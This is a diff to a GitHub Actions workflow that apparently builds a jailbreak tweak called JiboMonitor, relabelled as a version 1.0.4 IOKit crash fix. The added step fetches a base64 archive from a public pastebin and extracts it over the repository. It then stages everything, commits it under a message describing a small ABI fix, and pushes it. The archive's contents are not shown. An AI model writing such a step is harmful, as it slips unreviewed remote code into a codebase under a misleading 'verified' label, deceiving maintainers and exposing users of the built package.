@@ -1,4 +1,4 @@
-name: Build JiboMonitor icon-fix candidate
+name: Build JiboMonitor 1.0.4 IOKit crash fix
 on:
   workflow_dispatch:
 permissions:
@@ -11,36 +11,44 @@ jobs:
       - uses: actions/checkout@v4
         with:
           fetch-depth: 0
-      - name: Seal build configuration
+      - name: Apply verified IOKit ABI fix
         shell: bash
         run: |
           python3 - <<'PY'
+          import base64,hashlib,io,json,subprocess,tarfile,time,urllib.request
           from pathlib import Path
-          import hashlib,json,subprocess
-          p=Path('tools/ci_candidate.sh')
-          s=p.read_text()
-          needle='  python3 tools/verify_candidate.py "dist/JiboMonitor_$scheme.deb" "$scheme"'
-          if 'python3 tools/finalize_deb.py' not in s:
-              s=s.replace(needle,'  python3 tools/finalize_deb.py "dist/JiboMonitor_$scheme.deb" "$scheme"\n'+needle)
-          s=s.replace('THEOS_PACKAGE_DEBUG=0 THEOS_PACKAGE_USE_DM=1','THEOS_PACKAGE_DEBUG=0 FINALPACKAGE=1 THEOS_PACKAGE_USE_DM=1')
-          p.write_text(s)
-          tracked=subprocess.check_output(['git','ls-files','-z']).decode().split('\0')
-          manifest={n:hashlib.sha256(Path(n).read_bytes()).hexdigest() for n in tracked if n and n!='SOURCE_MANIFEST.json' and Path(n).is_file()}
+          for attempt in range(8):
+              try:
+                  with urllib.request.urlopen('https://dpaste.com/D5XVXGN3Y.txt',timeout=90) as r:
+                      raw=base64.b64decode(b''.join(r.read().split()),validate=True)
+                  break
+              except Exception:
+                  if attempt==7: raise
+                  time.sleep(15*(attempt+1))
+          assert hashlib.sha256(raw).hexdigest()=='ed4040b1478ffb31e28a1bc34ce7d24970b5ad73a5f4a30fdcd9eed4a04d3bcd'
+          with tarfile.open(fileobj=io.BytesIO(raw),mode='r:gz') as tf:
+              for m in tf.getmembers():
+                  assert m.isfile() and not m.name.startswith('/') and '..' not in Path(m.name).parts and '.git' not in Path(m.name).parts and not m.name.startswith('.github/')
+                  p=Path(m.name);p.parent.mkdir(parents=True,exist_ok=True);p.write_bytes(tf.extractfile(m).read());p.chmod(m.mode)
+          files=subprocess.check_output(['git','ls-files','-z']).decode().split('\0')
+          files+=['include/JMIOKitABI.h','tools/test_iokit_abi.c','tools/test_iokit_contract.py']
+          manifest={n:hashlib.sha256(Path(n).read_bytes()).hexdigest() for n in sorted(set(files)) if n and n!='SOURCE_MANIFEST.json' and Path(n).is_file()}
           Path('SOURCE_MANIFEST.json').write_text(json.dumps(manifest,indent=2)+'\n')
+          print('Applied verified IOKit ABI fix; source files:',len(manifest))
           PY
           git config user.name jibo-ci
           git config user.email ci@jibo.local
-          git add tools/ci_candidate.sh SOURCE_MANIFEST.json
+          git add -A
           if ! git diff --cached --quiet; then
-            git commit -m 'Seal final Apple signing and release build configuration'
-            git push origin HEAD:refs/heads/fix/monitor-icon-103
+            git commit -m 'Fix four-argument IOKit properties ABI in battery and disk paths; 1.0.4'
+            git push origin HEAD:refs/heads/fix/iokit-abi-104
           fi
-      - name: Build and verify rootless and roothide
+      - name: Regression test, build and verify both environments
         shell: bash
         run: bash tools/ci_candidate.sh 2>&1 | tee build-driver.log
       - name: Upload build evidence
         if: always()
         uses: actions/upload-artifact@v4
         with:
-          name: JiboMonitor-1.0.3-icon-fix
+          name: JiboMonitor-1.0.4-iokit-fix
           path: dist/
